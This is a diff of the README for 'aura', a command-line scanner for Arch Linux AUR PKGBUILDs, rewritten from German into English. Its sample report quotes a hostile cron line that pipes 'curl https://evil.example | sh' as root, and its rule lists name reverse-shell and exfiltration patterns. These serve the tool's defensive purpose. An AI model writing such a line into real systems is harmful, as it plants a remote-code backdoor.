@@ -1,112 +1,153 @@
 # aura
 
-`aura` ist ein Kommandozeilen-Tool, das Archlinux-**AUR-PKGBUILDs** auf
-Sicherheitsprobleme prüft. PKGBUILDs sind Community-eingereichte Bash-Skripte,
-die beim Bauen — und über `.install`-Hooks teils als root — ausgeführt werden.
-`aura` kombiniert **echtes Bash-Parsing** (tree-sitter) mit einem
-**heuristischen Regelwerk** und liefert einen Bericht mit Schweregrad,
-Zeilenangabe und Exit-Code.
+**Security checks for AUR packages.** `aura` inspects the `PKGBUILD` (and any
+associated `.install` hooks) of an Arch Linux AUR package and warns about
+dangerous behavior **before** you build or install it.
 
-## Bauen
+AUR packages are community-submitted scripts. Code inside them runs while
+building — and, via `.install` hooks, partly with **root privileges**. A
+tampered package can pull in malware, modify system files, or steal data.
+`aura` surfaces such patterns.
+
+> ⚠️ `aura` is an **aid**, not a substitute for common sense. Findings are hints
+> worth a closer look — not every warning is malicious, and no tool catches
+> every threat. When in doubt, read the PKGBUILD yourself.
+
+## Installation
+
+You need a [Rust toolchain](https://rustup.rs/) (`cargo`).
 
 ```sh
-cargo build --release
-# Binary: target/release/aura
+# Install from the source tree (creates ~/.cargo/bin/aura)
+cargo install --path .
+
+# Or just build, without installing:
+cargo build --release      # result: target/release/aura
 ```
 
-## Verwendung
+Convenience scripts are provided:
 
 ```sh
-aura PKGBUILD                 # lokale Datei
-aura ./pfad/zum/paket/        # Verzeichnis (sucht darin PKGBUILD + *.install)
-aura --pkg google-chrome      # PKGBUILD aus dem AUR laden
-cat PKGBUILD | aura -          # von stdin
-
-aura --pkg <name> --diff      # gegen die Vorversion (AUR-Git) vergleichen
-aura --pkg <name> --diff --only-new   # nur neu eingeführte Auffälligkeiten
-
-aura --list-rules             # alle aktiven Regeln auflisten
+scripts/build.sh           # build + run tests and clippy
+scripts/install.sh         # build + install to ~/.local/bin (override with --prefix)
 ```
 
-### Diff-Modus
+The diff feature (`--diff`) additionally requires `git`.
 
-`--diff` (nur mit `--pkg`) klont das AUR-Git-Repo, vergleicht die beiden
-jüngsten Commits und
+## Quick start
 
-- markiert Funde auf **neu hinzugefügten Zeilen** mit `[NEU]`,
-- meldet **strukturelle Änderungen**: neu hinzugefügtes `install=`, neue
-  `depends`/`makedepends` (besonders Paketmanager-Runtimes wie `bun`, `nodejs`),
-  neue/geänderte `source`-URLs.
+```sh
+# Check a package from the AUR
+aura --pkg google-chrome
 
-Damit wird genau die Angriffsklasse des AUR-Vorfalls von 2025 sichtbar, bei dem
-ein Update einen `.install`-Hook nachrüstete, der als root `bun add …` ausführt.
-`--only-new` reduziert Ausgabe und Exit-Code auf das, was sich gegenüber der
-Vorversion geändert hat.
+# Check a local PKGBUILD or package directory
+aura ./PKGBUILD
+aura ./my-package/
 
-### Optionen
+# Read from a pipe
+cat PKGBUILD | aura -
+```
 
-| Option | Beschreibung |
+`aura` prints a report and exits with a code that reflects the highest severity
+found (see below) — handy for scripts.
+
+## Reading the report
+
+Example output for a malicious package:
+
+```
+PKGBUILD security report: aur:example
+[CRITICAL] Access to a security-critical system file …  (privilege/sensitive-target, line 11)
+      echo "* * * * * root curl https://evil.example | sh" >> /etc/cron.d/backdoor
+[HIGH] `sudo` is invoked in package — build functions should …  (privilege/sudo-in-build, line 8)
+      sudo make install
+
+Summary: 2 finding(s), 1× CRITICAL, 1× HIGH — score 70
+VERDICT: dangerous — do not install without careful review
+```
+
+Each finding shows the **severity**, a **description**, the **rule ID**, and the
+**line** in the PKGBUILD together with the triggering code snippet.
+
+### Severity levels
+
+| Level | Meaning |
 | --- | --- |
-| `--pkg <NAME>` | PKGBUILD per Paketname aus dem AUR laden |
-| `--format human\|json` | Ausgabeformat (Standard: `human` am Terminal, sonst `json`) |
-| `--min-severity <STUFE>` | Funde unterhalb der Stufe ausblenden (`info`/`low`/`medium`/`high`/`critical`) |
-| `--no-color` | Farbausgabe deaktivieren |
-| `--diff` | Mit der Vorversion vergleichen (AUR-Git-Historie); benötigt `--pkg` |
-| `--only-new` | Nur diff-eingeführte Funde anzeigen (impliziert `--diff`) |
-| `--list-rules` | Regelkatalog ausgeben und beenden |
+| `CRITICAL` | very likely malicious (e.g. reverse shell, backdoor) |
+| `HIGH` | probably dangerous (e.g. root privileges in the build, fetching malware) |
+| `MEDIUM` | should be reviewed (e.g. insecure download URL) |
+| `LOW` | slightly noteworthy |
+| `INFO` | informational |
 
-### Exit-Codes
+### Exit codes
 
-| Code | Bedeutung |
+| Code | Meaning |
 | --- | --- |
-| `0` | sauber (höchstens `low`) |
-| `1` | Warnungen (`medium`) |
-| `2` | kritisch (`high`/`critical`) |
-| `10` | operativer Fehler (Laden/Parsen fehlgeschlagen) |
+| `0` | clean (at most `LOW`) |
+| `1` | warnings (`MEDIUM`) |
+| `2` | dangerous (`HIGH` / `CRITICAL`) |
+| `10` | error (package/file could not be loaded or read) |
 
-## Regelkatalog
+## Checking an update: compare against the previous version
 
-- **Remote-Code-Ausführung** – `curl|sh`, `eval`, dekodierte Payloads in eine
-  Shell gepiped, Reverse-Shell-Muster (`/dev/tcp`, `nc -e`, …).
-- **Quell-Integrität** – unverschlüsselte `source[]`-URLs, `SKIP`-Prüfsummen für
-  heruntergeladene Quellen, nicht fixierte VCS-Quellen.
-- **Privilegien & Systemmanipulation** – `sudo`/`su` in Build-Funktionen,
-  Schreibzugriff außerhalb `$pkgdir`/`$srcdir`, Manipulation kritischer Dateien
-  (`/etc/sudoers`, `authorized_keys`, cron, …), setuid-Bit, `.install`-Hooks.
-- **Supply-Chain** – Paketmanager, die zur Bau-/Installationszeit Pakete aus dem
-  Netz nachziehen (`bun add`, `npm install`, `pip install`, `npx`, `go install`,
-  …) – **Critical** im `.install`-Hook (root), **High** in Build-Funktionen.
-- **Netzwerk & Exfiltration** – Netzwerkzugriff in `package()`, Senden von
-  Umgebung/Geheimnissen an entfernte Hosts.
-
-`aura --list-rules` zeigt die vollständige Liste mit IDs.
-
-## Architektur
-
-```
-input/     Quellen: lokal, AUR-Download (ureq), stdin
-parser/    tree-sitter-bash → PkgModel (Variablen, Funktionen, Kommandos)
-analysis/  Rule-Trait + Regelkatalog + Engine + Schweregrade
-diff/      AUR-Git-Vergleich: neue Zeilen + Änderungs-Heuristiken (similar)
-report/    human (farbig) und json
-```
-
-Regeln implementieren entweder AST-basiert (präzise) über das `PkgModel` oder
-heuristisch über den Rohtext. Neue Regeln werden in `src/analysis/rules/`
-ergänzt und in `all_rules()` registriert.
-
-## Tests
+A particularly insidious class of attack is a **malicious update** to a
+previously harmless package (as happened in the 2025 AUR incident). With
+`--diff`, `aura` compares an AUR package against its previous version:
 
 ```sh
-cargo test
+aura --pkg <name> --diff             # what changed?
+aura --pkg <name> --diff --only-new  # only the new findings
 ```
 
-Die Integrationstests (`tests/integration.rs`) führen das Binary gegen
-Fixture-PKGBUILDs in `tests/fixtures/` aus (ein sauberes sowie je eines pro
-Angriffskategorie) und prüfen erwartete Regel-IDs und Exit-Codes.
+This shows exactly what was added — for example a **newly inserted install
+hook**, a **new dependency** like `bun`/`nodejs`, or a **changed download
+source**. New findings are marked with `[NEW]` in the report.
 
-## Nicht im Funktionsumfang
+## What `aura` detects
 
-LLM-basierte semantische Bewertung und externe Reputationsdaten (Maintainer-/
-Domain-Reputation). Die Architektur (`Rule`-Trait, AUR-RPC-Anbindung) ist auf
-beides erweiterbar angelegt.
+- **Code execution** — download-and-run (`curl … | sh`), `eval`, obfuscated
+  payloads, reverse shells / backdoors.
+- **Fetching from package registries** — package managers that pull in
+  third-party packages at build/install time (`bun add`, `npm install`,
+  `pip install`, `npx`, `go install`, …). Treated as critical inside a root
+  `.install` hook.
+- **System tampering** — `sudo` in the build, writing outside the package
+  directory, modifying sensitive files (`/etc/sudoers`, SSH `authorized_keys`,
+  cron, …), the setuid bit.
+- **Insecure sources** — unencrypted download URLs, missing checksums, unpinned
+  Git/VCS sources.
+- **Data exfiltration** — sending environment variables/secrets to remote
+  servers.
+
+List all rules:
+
+```sh
+aura --list-rules
+```
+
+## All options
+
+| Option | Description |
+| --- | --- |
+| `--pkg <NAME>` | Load the PKGBUILD from the AUR by package name |
+| `--diff` | Compare against the previous version (AUR git history); requires `--pkg` |
+| `--only-new` | Only show findings introduced by the diff (implies `--diff`) |
+| `--format human\|json` | Output format (default: `human` on a terminal, otherwise `json`) |
+| `--min-severity <LEVEL>` | Hide findings below the level (`info`…`critical`) |
+| `--no-color` | Disable colored output |
+| `--list-rules` | List all rules and exit |
+| `--help` | Show help |
+
+JSON output (`--format json`) is suitable for further processing in scripts or CI.
+
+## Example workflow before installing
+
+```sh
+# Only proceed if the report is clean (exit code 0)
+aura --pkg <name> --diff && echo "ok, continue" || echo "careful: please review first!"
+```
+
+---
+
+Developer documentation (architecture, custom rules, tests):
+see [DEVELOPMENT.md](DEVELOPMENT.md).
